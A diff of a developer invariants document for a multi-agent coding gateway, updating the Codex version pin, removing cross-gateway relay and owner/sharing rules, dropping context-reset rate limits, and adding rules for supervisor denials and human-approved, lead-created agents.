@@ -385,9 +385,9 @@ change is the wrong one. Grouped by where they bite. Architecture lives in
   store (file vs OS keyring) is chosen by config inside the home, not by whether `CODEX_HOME` is
   set, so pinning the default home stays harmless. No analogue of `claudeSessionEnv`'s skip exists.
   Whether a keyring login is scoped per-home or per-user is unverified.
-- `@openai/codex` is pinned to an exact minor (`~0.174.0`; pre-1.0, JSON-RPC schema regenerates per
-  release). It's an optional peer of core (`>=0.149.0 <0.175.0`: 0.149.0 is the oldest binary the runner
-  was verified against and the ceiling admits the `~0.174.0` the CLI ships and core develops
+- `@openai/codex` is pinned to an exact minor (`~0.177.3`; pre-1.0, JSON-RPC schema regenerates per
+  release). It's an optional peer of core (`>=0.149.0 <0.178.0`: 0.149.0 is the oldest binary the runner
+  was verified against and the ceiling admits the `~0.177.3` the CLI ships and core develops
   against; a `~` range there once excluded exactly that version; absent -> profiles report unavailable,
   creates throw the install message) and a real dependency of the CLI. The runner drives the binary
   directly with no SDK in between (`@openai/codex-sdk` is exec-only, no app-server client), resolved
@@ -800,7 +800,7 @@ change is the wrong one. Grouped by where they bite. Architecture lives in
 - `ProfileEngine` stays a closed union on purpose, but adding a member is additive, not a
   `PROTOCOL_VERSION` bump (verified when the Gemini engine landed): TS clients read the server-stamped
   `capabilities` before `ENGINE_CAPABILITIES[engine]`, the Rust core decodes an unknown engine as
-  `Unknown`, and `peers.ts` drops an unknown engine from a relayed origin.
+  `Unknown`.
 - The capability record is dual-sourced: `ENGINE_CAPABILITIES` in protocol (browser-safe default)
   and the server-stamped `ProfileInfo.capabilities`/`SessionInfo.capabilities` (wire truth, wins
   when both exist). A conformance test pins the adapters to the protocol record by identity.
@@ -1467,7 +1467,7 @@ A goal is engine state (Claude `/goal`, codex thread goals) the runner normalize
 - **Reach.** No `target` is the caller. A target is accepted only as a local member of the team the caller leads
   (`agents.members`, by id or name), and only where the peer rule lets the lead send to it (`scopeMatches` +
   `peerOps(...).send`). Anything else, a member aiming at its lead included, is refused with the same line. The check
-  runs again inside the lock on the captured target id: a member that left the team, or whose scope or owner rule
+  runs again inside the lock on the captured target id: a member that left the team, or whose scope
   changed, during the wait is refused there.
 - **Dormant sessions are woken** (`parking.ensureLive`, then the attach's `restored` wait), like a peer send: the change
   needs the engine. Two exceptions answer from the record: a clear with no goal is a no-op, a pause with none is 409.
@@ -1482,7 +1482,7 @@ A goal is engine state (Claude `/goal`, codex thread goals) the runner normalize
   active and re-arms on `goal_changed`, so pausing it lets the timer fire. Explicit sleep is the runner's to pause
   first. Claude never starts a goal turn by itself, so its goals do not hold sleep off.
 - **A peer's `/goal` is text.** Peer sends go through `sendMessage` with an `origin` (the envelope), never through the
-  goal path; `goals.test.ts` and `peer-relay.test.ts` pin it on the gateway and relay paths.
+  goal path; `goals.test.ts` pins it.
 - **Clients draw a goal from `protocol`, never their own words.** `goalNoticeRow(notice, goal)` is the transcript
   row (an ordinary `notice` item, so the TS renderers need nothing new); `cardStatus` puts `goalCardText` between the
   status label and the checklist (a met goal leaves the card); `goalHoldsEngine` is the codex "keeps the engine awake"
@@ -1510,15 +1510,14 @@ A goal is engine state (Claude `/goal`, codex thread goals) the runner normalize
 - **The tool schedules; the gateway runs it.** `context_reset` can only ever be called mid-turn, so
   the handler records `{ prompt, reason }` in `ContextResetService` and answers "scheduled, end your
   turn". It refuses up front, so the agent sees why: not granted, a job run, a reset already
-  scheduled, the rate limits, or input the engine cannot confirm (`UNCONFIRMED_INPUT`). The run
+  scheduled, or input the engine cannot confirm (`UNCONFIRMED_INPUT`). The run
   waits for the next `status_changed: idle`.
 - **A turn that ends in an error cancels it.** A `turn_result` with `isError` between the request
   and the idle drops the pending reset, which covers an interrupt. The tool's answer already tells
   the agent so. A session that closes or leaves the registry drops it too.
-- **Rate limits are in-memory, per gateway generation, keyed by the session id.** `minIntervalMs`
-  (10 min) and `maxPerHour` (3) count completed resets only; the id is stable, so they hold across
-  the cut, and a restart forgets them. That is deliberate: the limits stop a confused
-  loop, not a determined operator.
+- **Resets are never rate-limited** (Tobias, 2026-12-12). There is no minimum interval and no
+  hourly cap: the old 10 min / 3 per hour limits refused legitimate back-to-back resets. The only
+  serialization is one pending or running reset per session.
 - **The grant is decided at build, like the shell tools.** `buildRunner` stamps
   `config.contextReset` (transient, never persisted) from request `agentContextReset` ??
   profile `defaults.agentContextReset` ?? the gateway `default`. The engines register tools once
@@ -1595,10 +1594,9 @@ has the shape; these are the ways to get it wrong.
   list: the transcript has to read the same on replay as it did live.
 - **`#Name` is a hint the gateway resolves, and only for a human.** The composer writes
   `peerMentionSlug(title, id)` after the `#`; `mentionsFor` folds it with `peerMentionKey`
-  against the **composed** directory's `list(from)`, relay rows included (local rows first) - so
+  against the directory's `list(from)` - so
   scope, self-exclusion, ordering and the scoped-sender-stays-local rule are the *same* rules
-  `peers_list` answers with, and the picker reads that same list over `GET /sessions/:id/peers`.
-  Resolving against `PeerService.list` alone is how remote names once went unresolved - and `withPeerContext` appends
+  `peers_list` answers with, and the picker reads that same list over `GET /sessions/:id/peers` - and `withPeerContext` appends
   `peerMentionsEnvelope` to the **model input only**. The transcript keeps the bare typed text,
   exactly as it does for `peerMessageEnvelope`. `routes/ws.ts`'s `user_message` is the only place
   `SendMessageOptions.mentions` is ever set, which makes the invariant structural: **`origin` and
@@ -1620,12 +1618,28 @@ has the shape; these are the ways to get it wrong.
   live sessions list": the rule binds *substitution* - `peerSendTarget` drawing a name where an id
   was - and here the characters on screen are `#Astra` either way. Never render a resolved title
   in place of a typed token.
-- **`peers_reset` is the lead's, for its own members, within one owner.** `peerOps(...).reset` is
-  true only when the target's `agent.lead` is the sender's agent id and both share an owner (the
-  `ALL_OPS` branch); a cross-owner team, a teammate, a shared card and anything relayed get
-  `false`, and `peer-relay.ts` refuses every `gateway:session` id outright. It needs no grant on the
+- **`peers_reset` is the lead's, for its own members.** `peerOps(...).reset` is
+  true only when the target's `agent.lead` is the sender's agent id; a teammate gets
+  `false`. It needs no grant on the
   member (`agentContextReset` is the member's permission to reset *itself*), but it is gone when
   the gateway turns agent resets off (`agentContextReset: false`), since it runs on that service.
+- **A supervisor denies, it never approves.** `peers_deny` has no allow parameter and the
+  service builds the decision as a `{ behavior: 'deny' }` literal, so no input can turn it into an
+  approval. The grant is `agentSupervisors` in gateway config, keyed by agent ids on both sides
+  (never names: a rename needs no card, so a name grant could be taken), read with `Object.hasOwn`,
+  stamped as the transient `peerSupervisor`, and stripped from any request: no tool, card or
+  `agent_update` can grant it. Reach is re-read at cut time and before the interrupt's reason
+  lands. A supervisor's reset keeps the keep-for-human refusals: deny the pending approvals first.
+  `peers_interrupt` checks the reason can be delivered (hops, rate limit, a cut, a bypass job)
+  before it stops anything, then runs `EngineRunner.interruptDenying`: every pending approval is
+  denied with `interrupt: true` (the Claude SDK stops, codex answers `cancel`, agy `cancelled`,
+  gateway shell-write cards included) as one batch that holds each engine's own interrupt
+  follow-up (`interruptingBatch`, else agy re-entered `interrupt` and settled the rest as
+  `interrupted`), then the turn is interrupted exactly once. A plain deny first would hand the model its refusal and let it run on
+  until the interrupt landed, and the Claude runner's own interrupt leaves an approval standing
+  unless the SDK aborts it. Provider sessions are refused outright for interrupt and deny: their
+  deny follow-up starts a turn of its own. A member whose lead record is gone (startup
+  reconciliation keeps its `lead` id) and any qualified mesh id never match.
 - **A reset never takes what the human is waiting on.** It is refused while the member has a
   pending approval, a `waitingOn: 'human'` status, or a running shell. The same check, plus "its
   lead still exists", is the `guard`: asked when the turn ends and again inside the cut's lifecycle
@@ -1637,7 +1651,7 @@ has the shape; these are the ways to get it wrong.
   is sent as a plain `user_message`, which the member would read as its human. So the cut carries
   no prompt, and `done` hands the prompt over through `deliver` with the lead's `origin` once the
   cut ran, re-reading both sides (the cut built a new runner). The hop bound is checked when the
-  reset is scheduled, and the hand-over skips the per-minute limit (the reset has its own), so it
+  reset is scheduled, and the hand-over skips the per-minute limit, so it
   rarely refuses after the cut; when it does, or a crash falls between the commit and the
   hand-over, the prompt is lost to `diagnose('peer-reset')` and the member sits idle.
 - **The loop guard is a hop chain reset by a human.** Each delivery carries `hops` (every session
@@ -1722,7 +1736,7 @@ code map in `docs/PACKAGES.md` server.
   `UNANSWERED_STALLED`; a non-idle status disarms the bound; a gateway close drains every queued cut
   with `QUEUED_CUT_RELOADED`. Every drop reaches its caller (`CutOutcome` carries the reason): a typed
   `/clear` gets a `protocol_error` plus a `notDelivered` ack, never silence, and the `context_reset`
-  adapter rejects, so a reset that never ran is never counted against the rate limit. Any new
+  adapter rejects, so the agent's reset never reports a cut that did not run. Any new
   deferred operation follows the same rule: evaluate current state at admission and on every event,
   and give every wait a bounded idle, terminal and reload outcome. Codex and provider have no `inputSnapshot`; they confirm, so they never refuse this way.
   `pnpm smoke:cut` proves the claude stamping on a real CLI, an early interrupt included.
@@ -1797,17 +1811,14 @@ A named session ("agent") is a session record plus an identity row in the agent 
 (`agents.json` in the CLI) under the same id. Naming changes nothing about conversations: every
 session, named or not, cuts the same way (§ Conversation cut).
 
-- **Field authority.** The record owns `conversation`, `owner`/`scope`, `requested` (what the next
+- **Field authority.** The record owns `conversation`, `scope`, `requested` (what the next
   conversation starts from), `running`, `runtime` and the history. The index owns name, avatar,
-  sharing, lead, order, remote team state and roster. `PATCH /agents/:id` takes the
+  lead, order and exposure. `PATCH /agents/:id` takes the
   lifecycle lock, validates the whole patch (`previewUpdate` plus the settings' create ladder)
-  before any write, writes the record (`requested`, `owner` and the runtime's copy) first, then the
+  before any write, writes the record (`requested`) first, then the
   index. Engine settings are always merged from the record's `requested`, never from the index,
-  which keeps only a cache for the synchronous readers (owner stamping, the permission-mode check
-  of a team across owners); `syncSettingsCache` reconciles settings and owner from the record
-  before every update, after an index write that refused or threw, and at startup. An owner
-  transfer rewrites `owner` in the record, `requested`, `running`, the runtime's info and config,
-  parking's remembered config and the live runner, so a wake, a cut or a restart keep it. `AgentInfo.config`
+  which keeps only a cache for the synchronous readers; `syncSettingsCache` reconciles settings from
+  the record before every update, after an index write that refused or threw, and at startup. `AgentInfo.config`
   reads set and cleared engine settings from `requested`, so it shows the profile the create pinned.
 - **Create named: record, index row, start.** `POST /agents` and `POST /sessions { agent }` open
   the record (read back), write the index row in `createRunner`'s `beforeStart`, then start the
@@ -1864,16 +1875,16 @@ session, named or not, cuts the same way (§ Conversation cut).
   (`config.engineHome`), so an entry reads the store it was written to.
 - **Past conversations are read-only on every path.** `GET /sessions/:id/conversations[/n]` and the
   WS `?conversation=n` replay bypass `resolveSession` and authorize on the entry's frozen `auth`
-  (owner and scope as they were at the cut), so a later scope or owner change neither leaks old
+  (scope as it was at the cut), so a later scope change neither leaks old
   history nor locks out its readers. A history socket accepts no command and never falls through
   to the current runner, and its info is never decorated from the live session (no current name,
-  team, shells or owner). Erase (`DELETE .../conversations/:n`, operator) forgets the gateway's
+  team or shells). Erase (`DELETE .../conversations/:n`, operator) forgets the gateway's
   pointer, keeps n, times, executions and `auth`, and reads as `unavailable`; the current
   conversation is refused (409) and n is never reused.
 - **Closing an unnamed session keeps its history.** `DELETE /sessions/:id` appends the current
   conversation and sets `closedAt` (`closeLocked`); the record lists only under `?closed=1` and its
   past conversations stay readable. A job run is the same unnamed session and never cuts.
-- **Tombstones are not agents.** Outside lookup, teams, relay publishing and name reservation;
+- **Tombstones are not agents.** Outside lookup, teams, peers and name reservation;
   `GET /agents?retired=1` lists them with history rows read from their closed records.
 
 ## Agents and teams (`/agents`, `SessionInfo.agent`)
@@ -1902,166 +1913,37 @@ sessions). `docs/ARCHITECTURE.md` § Agents and teams has the shape.
   (removed 2026-12-07): standing guidance lives in the project's instruction files.
 - **`/agents` is operator-only** (route auth `operator`, the same 404 as a missing route).
 - **Every agent write is one serial transition** (`AgentService`: `create`, `patch`,
-  `update`, `retire`, `drop`, `reserveJoin`). Validation, reservation and the write run together against
-  the record as it is at write time, so two concurrent moves cannot form a cycle and a write
-  prepared before an await (a reconcile answer) patches only its own fields and never restores an
-  old lead. Nothing awaits another gateway inside one: ask first, then patch. `create` is the only whole-record write; `patch` on a retired id
-  is a 404, so a late patch never revives an agent, and `create` refuses a retired or duplicate
-  id. `retire` writes the lead and its released members as one store `apply`. `close()` (from `releaseDirectories`) refuses every later
-  transition and resolves once the write in flight has landed; server close awaits it. `TeamLinks.reconcile` never rejects (timer and relay welcome launch it
-  unhandled) and a pass stops at its next step once `stop()` runs.
-- **A remote join is a reservation, not a lock, and it has an op.** `reserveJoin` runs
-  `leadRefusal`, mints the join's `op` and marks the agent joining before the `team.join` frame;
-  for an existing agent it also writes `pendingJoin` to the store in the same transition (a draft
-  has no record: a crashed create leaves no agent, and the lead's half dissolves). While it stands,
-  the agent cannot change lead, be anyone's local lead, be invited or accept a join, and
-  `inboundStatus` answers `known` for that op even as an unsaved draft. The commit
-  (`create(draft, joined)` or `update(.., { joined })`) requires the reservation with the same op;
-  retiring the agent drops it, so the commit is refused and `TeamLinks` sends `team.leave` to
-  withdraw the lead's acceptance. A `pendingJoin` read back at hydrate is a restored reservation:
-  reconcile asks the lead for its op and commits on `known`, drops it on `known: false`, and waits
-  on silence. PATCH `lead: null` cancels any join (in flight or restored) and sends `team.leave`
-  for its op; a late acceptance then finds no reservation and is withdrawn. Status answers echo the
-  asked op and are matched on it, since a binding and a rejoin can name the same pair.
-- **Every edge carries the op of the join that made it** (`remoteLead.op` on the member,
-  `remoteMembers[].op` on the lead), and `team.leave`, `team.release` and every `team.status` edge
-  carry it too. Each side acts only on its own current op, so a late leave never removes a later
-  membership, and the lead's question about an op the member no longer holds is answered
-  `known: false`. The op is the member's consent: the member's gateway decides its own `lead`, and
-  nothing read from a lead (rosters included) ever sets it. A join frame without an op is refused.
+  `update`, `retire`, `drop`). Validation and the write run together against the record as it is
+  at write time, so two concurrent moves cannot form a cycle and a write prepared before an await
+  patches only its own fields and never restores an old lead. `create` is the only whole-record
+  write; `patch` on a retired id is a 404, so a late patch never revives an agent, and `create`
+  refuses a retired or duplicate id. `retire` writes the lead and its released members as one store
+  `apply`. `close()` (from `releaseDirectories`) refuses every later transition and resolves once
+  the write in flight has landed; server close awaits it.
 - **Teams are one level deep, enforced in one place.** `leadRefusal` refuses a lead joining a team,
   anything joining a member, and self-leading, as 409s whose `error` is drawn as the drop tooltip,
   so the strings are UI copy. A team is only "some agent has `lead` = me"; there is no team record.
+  Every top-level agent is a lead; there is no lead role.
+- **Teams span paired gateways through the mover's gateway** (§ The mesh). `PATCH /agents/:id { lead:
+  "gatewayId:agentId" }` on the member's gateway runs `joinRemoteLead`; the lead's gateway records
+  `remoteMembers` on the lead. `hasMembers` counts them, so a lead with only remote members still cannot join.
 - **The peers rule is `teamReaches(from.agent, to.agent)` after the scope rule**, a pure function in
-  `protocol`. A member is published to the relay only when its team spans gateways
-  (`AgentService.spansGateways`) **and** the connection negotiated `teams` (a link with teams off
-  would list it to everyone), and only then does a member reach the relay (`reacher` in `peer-relay.ts`).
-  Every remote team claim is checked against this gateway's records first
-  (`AgentService.vouches`): the agent id must name the gateway the origin or row came from, and a
-  claim to be a member of a lead **here** needs that lead's accepted `remoteMembers` entry, and a
-  claim to a lead on a third gateway needs that lead's roster, cached by `TeamLinks` because an
-  agent here is bound to the same lead, listing the claimant and confirmed within `rosterFreshMs`
-  (60 s). Without a fresh roster teammates are denied while the member stays restricted. The gateway applies this to inbound peeks and sends (`teamAdmits`, then
-  `teamReaches` over the origin and the qualified target, so a remote member cannot reach an
-  outsider here either), to every remote row, and to peek answers. A peek answer travels through
-  the relay unqualified, so both ends qualify it with the answering gateway (`qualifyEntry`,
-  `relayPeek` in `services/peers.ts`). Refusals read as "no such session", the scope rule's posture.
-- **A peer message is captioned with the sender's agent name**, not its session title, both locally
-  and across the relay (the relay's `originOf` uses `agent.name ?? title`). Remote rows carry
-  `agent`, `role`, `team` and `owner`; a remote member's `team` is resolved from the visible lead row
-  or, when the lead is local, from this gateway's own agents.
-- **A cross-gateway edge has two halves, each written only by its own gateway** (`TeamLinks`,
-  `services/team-links.ts`). The member's gateway holds `lead` as a qualified `gateway:agentId`
-  plus a `remoteLead` cache; the lead's gateway holds an `accepted` entry in `remoteMembers`, which
-  it publishes as the registry entry's `accepts` so the relay can validate the member's claim.
-  `lead` stays set on the member whatever happens, so every `lead !== undefined` check fails closed.
-  A qualified lead is only ever written with the relay's `team.join` answer in hand
-  (`AgentService.update(id, patch, { joined })`); the rest of a PATCH lands first, so a bad name never
-  strands a join the lead accepted.
-- **Only an authoritative answer dissolves an edge.** The 15 s reconcile (and one on every relay
-  `welcome`) sends `team.status` per other gateway; `known: false` from that gateway removes the
-  edge, while offline, a timeout or an edge the rules drop from the answer only marks it
-  (`remoteLead.state: 'unreachable'`, `unreachableSince` on the lead side). An agent mid-join counts
-  as holding its edge (the reservation above), so a lead-side reconcile racing the member's write
-  is not answered "unknown".
-  Leave, release and retire send a frame best-effort and never wait for the other side.
-- **The lead's gateway issues its roster; member gateways only cache it, in memory.** Members are
-  derived (local members plus accepted remote entries), never stored; `roster: { epoch, rev,
-  digest }` on the lead is bumped and persisted before a changed list is sent. Rosters ride
-  `team.status` both ways (the lead's request, its answer to a member gateway), and any write that
-  changes a spanning lead's list schedules a reconcile within `soonMs`. A member gateway takes only
-  rosters for leads of the gateway that sent them and bound to an agent here, refuses a lower
-  revision, takes an equal or higher one or a new epoch, and never an epoch it replaced. It reports
-  what it holds as `seen`; a lead behind a member's revision (a restored store) starts a new epoch.
-- **Agent records carry `schema` (2).** Every hydrate normalizes them deterministically and writes
-  the changes in one `apply`: halves from before ops get `legacyOp(lead, member)` and state
-  `unconfirmed` (restricted, and while its lead's `accepts` and roster leave it out, no gateway or
-  relay vouches for its claim, so it reaches nobody) until the first status
-  exchange where the other side holds the same op confirms them, or `known: false` dissolves them.
-  A conflicting migrated edge (a member that also leads, a lead that is also a member) is neither
-  asked about, answered for nor confirmed, through one `#eligible` test, so it stays unconfirmed
-  until the lead dissolves it and sends `team.release`. Before `hydrate` a gateway gives no status
-  answer (rows without `known`) and refuses team frames: an empty store must never answer "unknown",
-  which would dissolve every edge the other side holds. A record with a higher schema is loaded and never written,
-  reconciled or published, not even as a plain session (`PeerAgentTeams.withheld`). Rollback:
-  3.6.1 reads a remote `lead` as a member of a missing local lead (restricted).
-- **Acceptance is an invitation or `relay.teams.acceptFrom`, by agent owner.** `POST
-  /agents/:id/remote-members { agent, owner? }` records a 10 min `invited` entry with the owner the
-  invitee must join under (the lead's own when omitted); a join is accepted only when the origin's
-  owner (the relay's, see § Relay) matches it. A stored edge holds only for the owner it was agreed
-  with, and a join or status answer that names no owner is refused (the joiner sends `team.leave`):
-  absence is never a wildcard. `acceptFrom` waives the invitation only when the
-  joining agent's owner is the lead agent's. An accepted member that rejoins under another owner
-  than the one stored on its entry needs a new invitation.
-- **Owners are per session and per agent, stamped once** (R3 workstream F,
-  `_docs/plans/R3-F-OWNERS.md`). A session's `SessionInfo.owner` is the runner config's durable
-  `owner` (agent's owner > profile `owner` > server option `owner` / CLI `--owner` > the relay's one
-  enrolled owner), echoed by `baseInfo`; an agent's `owner` is resolved at create or naming and
-  persisted, and an agent still without one is stamped from its profile at hydrate and at each
-  welcome once an owner is known, never re-resolved. A gateway is multi-owner when its profiles and default, the owners
-  its records still carry (seeded at hydrate, added as sessions resolve and as snapshots go out),
-  and every owner the relay ever enrolled it with in this process come to more than one: counting
-  config alone forgets a session kept from before a profile edit. There a session or agent that
-  resolves to no owner is refused (409), and
-  `peerOps` matches a missing owner with nobody. Profile and enrollment edits never move an
-  existing agent; `PATCH /agents/:id { owner }` does, and only outside teams (no lead, members,
-  invitations or pending join).
+  `protocol`. Refusals read as "no such session", the scope rule's posture. `qualifyAgent` stays
+  for gateway-qualified ids (`gateway:agentId`), which the mesh compares across gateways.
+- **A peer message is captioned with the sender's agent name**, not its session title. Rows carry
+  `agent`, `role` and `team`.
+- **A record with a higher `schema` is loaded and never written**, nor reconciled (`frozen`).
 - **Agent names are unique per gateway, ignoring case** (`AgentService.nameRefusal`, 409 on
   create, naming and rename, re-checked inside the create transition). Names address agents in `#`
   mentions and `peers_send`, so a twin would be unreachable by name. Naming without a name takes
   the session title through `freeName` ("Title 2") instead of refusing.
-- **A relay-defaulted owner is read, never stamped.** A gateway enrolled without an owner gets the
-  relay's placeholder (`operator`) with `defaulted: true` on `welcome`/`owners`. `OwnerService`
-  keeps it out of the enrolled set and out of `multi()`: `stampOwner`/`forProfile` (create, naming,
-  `stampOwners`, session-factory) answer only explicit owners and may leave a record unstamped;
-  `defaultOwner`/`ownerFor` (`decorate`, meta, peers, team links) fall back to the placeholder while
-  nothing else names an owner. So on the wire nothing changes, and the first explicit enrollment
-  stamps every unstamped agent once (`stampOwners` on `online` and on `ownersChanged`). This is the
-  laptop incident of 2026-10-08: 10 agents persisted `owner: operator` and could no longer team
-  with MAGWIN's `tobias`.
-- **Renaming an owner is `POST /owners/rename { from, to }`** (operator; CLI `workerdeck owners
-  rename`). A rename, not a transfer: whole teams move together, live sessions get
-  `Runner.setOwner` plus parking's live config, and stored records are rewritten in place. `to`
-  must be `known`. Refused (409, nothing written) while an agent of `from` holds an edge to another
-  gateway (`remoteLead`, `remoteMembers`, `pendingJoin`, a join in flight, or frozen): the other
-  side stored `from` for it. The retained owner set is rebuilt afterwards so a renamed-away owner
-  stops making the gateway look multi. A profile still naming `from` keeps stamping new sessions
-  with it; that is configuration, edit it. Never hand-edit `agents.json` under a running gateway.
-  Parking's rename rewrites live sessions' stored records too (else a restart restores `from`),
-  after draining queued writes (a first save in flight is not listed yet), and no wake overlaps it: it awaits wakes in flight, and a wake asked for meanwhile waits on
-  `#renaming`, because a runner factory still building from the old record would register `from`
-  after the rewrite (`parking-rename.test.ts`).
-- **One peer rule, local and remote: `peerOps`** (`protocol/agents.ts`), answered per operation (list, send, peek). The team rule, and sessions of different
-  owners reach each other only through a team (lead and member, or teammates), or as two
-  **shared** top-level agents: a card (no paths, profile, context or checklist) and messages,
-  never a peek. Both sides must be shared; members and plain sessions never are. Nothing of
-  another owner is sent to a session in `bypassPermissions` or `dontAsk`, team or not, and such a
-  session is never published as shared. The relay's `teamAllows` + `accessOps` mirror it with
-  team claims checked against the lead's accepts; the target gateway re-checks every inbound
-  frame against the current record, and checks a send once more on the woken runner right before
-  `sendMessage` (a wake is asynchronous), so lowering sharing blocks the next frame. A target that
-  names no owner takes this gateway's one owner (`OwnerService.defaultOwner`, which counts profile
-  owners and the relay's enrolled owners too), never the sender's. A team across owners refuses, at
-  join on both gateways, an agent whose effective mode (live session, config, profile default) is
-  `bypassPermissions` or `dontAsk`; a later switch is caught at delivery. `PATCH
-  /agents/:id { sharing }` republishes at once. `AgentInfo.sharing` is stored at create (the
-  request, else profile `defaults.sharing`, else `agentSharing.default` / `--agent-sharing`, else
-  private), absent
-  reads as private, and a gateway with `agentSharing.allowShared: false` (`--agent-sharing never`)
-  publishes no agent as shared without rewriting records (R3 workstream G,
-  `_docs/plans/R3-G-SHARING.md`). Private never cuts a team: lending a member works whatever
-  either side's sharing says. A local join to a lead of another owner needs
-  `crossOwner: true` on the request (create, naming, PATCH); `crossOwnerDrop` in `ui` tells a
-  client when to ask. Owners separate agents, not people: everyone holding a shared gateway's key
-  is a co-administrator of every owner on it.
-- **Clients join leads across gateways through each gateway's `GatewayMeta.relay`.** `groupRows` takes
-  `relayHosts` (relay gateway name to client host id, `relayHostsOf`), and a member whose
-  `AgentRef.leadGateway` names an unconfigured gateway draws top-level. A drop across gateways is two
-  operator calls in `runTeamMove` (`@workerdeck/client`, shared by web and VS Code): invite on the
-  lead's gateway, then PATCH the qualified lead on the mover's; `teamDropRefusal` refuses it without
-  both relay identities online with `teams`, or between two agents of different owners (their
-  `SessionInfo.owner`, falling back to the host's relay owner for an older gateway).
-  VS Code reads the relay identity on the same `/meta` poll as locality (`relayOfCached`).
+- **One peer rule: `peerOps`** (`protocol/agents.ts`), answered per operation (list, send,
+  peek, reset): scope first, then the team rule (`teamReaches`), nothing else. Inside one gateway every top-level
+  session reaches every other; a member reaches only its lead and teammates; only a lead resets its own member.
+  Owners and sharing were removed in 5.0 (Mesh phase 3, step 1): `owner`, `sharing` and `crossOwner` on a create,
+  PATCH or `SessionAgentRequest` answer 400 with the reason (`lib/removed-fields.ts`), and so does a profile or a
+  server option naming them. A send is re-checked once more on the woken runner right before `sendMessage` (a wake
+  is asynchronous).
 - **No team-change notice.** Telling a member it joined would be a message, and a message starts a
   paid turn on an idle session; members learn their team from `peers_list` (`agent`, `role`, `team`). `agent` (the agent's name)
   is what a model addresses by: a session's title is its topic, so `smoke:teams` failed on titles alone.
@@ -2110,7 +1992,7 @@ sessions). `docs/ARCHITECTURE.md` § Agents and teams has the shape.
   moving face cost about 10% GPU, a visible list about 60% in VS Code. `motion-clock.ts` owns it: a
   component that can show a loop calls `useMotionClock(active)`, which sets `data-motion-clock` on
   the root while anyone is joined; `theme.css` then pauses every looping class (`.wd-face *`,
-  `.term-shimmer`, `.animate-spin`, `.animate-pulse`, the scrubber marks) and one interval advances
+  `.term-shimmer`, `.animate-spin`, `.animate-pulse`, the scrubber marks, the drawn row marks' `.term-rowmark-run` and `.term-rowmark-breath`) and one interval advances
   those paused `CSSAnimation`s by the elapsed time (14 cards: GPU 32% to 10%). The cost is the frame
   rate, not the number of moving parts. A new looping animation joins the clock: add its class to
   both the CSS rule and `CLOCKED_ANIMATIONS`, and call the hook where it renders; one-shot enter and
@@ -2119,99 +2001,139 @@ sessions). `docs/ARCHITECTURE.md` § Agents and teams has the shape.
   `.wd-face[data-paused]` stay frozen.
   Every agent row, team members included, fills the backdrop to context use: amber from `CONTEXT_CAUTION` (30%), coral from `CONTEXT_CRITICAL` (50%), one `contextWarning` rule in TS and Rust.
 
-## Relay (cross-gateway peers)
+## Lead-created agents (`agent_create`, `agent_update`, `agent_remove`, `profiles_list`, `agent_done`, `services/lead-agents.ts`)
 
-`docs/ARCHITECTURE.md` §Across gateways has the shape. These are the invariants.
+- **Every create is a card a person answers.** `agent_create` raises its own approval inside the
+  tool (`EngineRunner.#proposeAgent`, the `shell_propose` pattern), so no engine mode, classifier
+  or `bypassPermissions` skips it; the Claude runner pre-allows the tool with a PreToolUse hook so
+  the engine's own step is not a second gate. Only an operator may allow it (`proposalRefusal`,
+  403 `AGENT_CREATE_REFUSAL`); anyone who sees it may decline. The create then runs as an operator
+  (`createNamedSession` with an operator `AuthContext`), so the child is `createdByOperator`.
+- **`plan` resolves before the card, `create` runs what was shown.** Omitted fields come from the
+  lead's live session; model and effort are inherited only when the profile is the lead's, since a
+  model id rarely crosses engines. `plan` vets everything a create would refuse (name taken, cwd
+  roots, unknown profile, bypass disabled) so a person never approves a card that then fails.
+  The engine follows the profile; there is no `engine` field.
+- **A model the profile does not offer is refused before the card, only where the list is the truth.** `#checkModel`
+  (create and update) checks an explicit model against the profile's `forResponse` models on codex and gemini
+  (pinned catalogs), and on Claude only once `ProfileModels` holds that account's own list: the static Claude
+  catalog lacks access-gated models (Mythos), so refusing from it would block a model the account runs. Provider
+  profiles serve whatever their endpoint does and are never checked. `profiles_list` (lead-only, read-only, no card)
+  returns the same `forResponse` view as JSON rows of exact ids, so what it lists is what the check accepts.
+- **Leads only, decided at build and again at call.** The factory offers `agent_create` to an
+  operator-created agent that is not a member (`agentTeam`) and `agent_done` to a temporary one;
+  tool lists are fixed at engine start, so a lead dragged into a team keeps the tool until its next
+  build, and `LeadAgentService.#leadOf` refuses it at call time. Cap: `LEAD_MEMBERS_MAX`.
+- **Temporary is a team member with `temporary: true`, not a second relation.** `agent_done`
+  stores the handoff on the agent, sends `agentHandoffText` to the lead as a peer message, and
+  retires the agent on its next idle (the tool is called mid-turn; retiring inside the call would
+  close the session under its own tool). The tombstone keeps `temporary` and `handoff` for
+  `GET /agents?retired=1`. Retiring the lead retires its temporary members even under `release`;
+  clearing the lead or `PATCH { temporary: false }` (Keep agent) makes it a permanent member.
+- **`agent_update` and `agent_remove` ride with `agent_create`** (the same lead flag, `AgentLeadGates`) and reach
+  only the lead itself and its own members (`#teamAgent`, by id or name); another lead, its members and agents of
+  no team read "not on your team". Name, avatar (`changeFace`) and keep apply at once; the engine settings raise an
+  `agent_update` card (pre-allowed in the Claude runner like `agent_create`, operator-only to allow,
+  `AGENT_UPDATE_REFUSAL`) and are vetted by `previewSettings`, which is `requestedFrom` without the write, so the
+  card's before and after are what the person's PATCH would request. The apply is one `updateAgent` with the
+  operator `AuthContext`, landing at the next conversation like any edit; a mixed call applies nothing until the
+  card is answered. `agent_remove` is the person's paths: `release` is `PATCH { lead: null }` (which also clears
+  `temporary`), `retire` is `retireAgent`, never on the lead itself.
+- **Ids before names, and the card must still hold at apply.** Agent names may equal another agent's id (the
+  person's rename allows it; the lead's refuses ids and UUID-shaped names), so `#teamAgent` matches an exact id
+  across the team before any name, and `update` resolves the proposal strictly by id. `update` re-runs
+  `previewSettings` under the agent's lock (the `guard` of `updateAgent`) and refuses with 409 if the caller no
+  longer leads, the target left its team, any engine setting (kept off the card, in a `WeakMap` by proposal) or a
+  change's `after` moved, or the name or `temporary` for a keep moved since the card. A temporary member kept or released after
+  its `agent_done` stays: the pending retirement is cancelled, and the idle retire re-checks `temporary` and the
+  lead under the lock. `updateAgentLocked` re-checks the patch after vetting and restores the record's `requested`
+  when the index write then refuses (a name taken meanwhile), so a refused PATCH changes nothing.
 
-- **The gateway is authoritative; the relay only caches.** The relay never edits a gateway's
-  rows. It replaces them on `registry.snapshot`, applies `registry.delta` only when `seq` is
-  exactly one more than the last, and otherwise sends `registry.resync`. A digest mismatch at the
-  same `seq` resyncs too; a digest at a different `seq` is in flight and ignored. A dropped socket
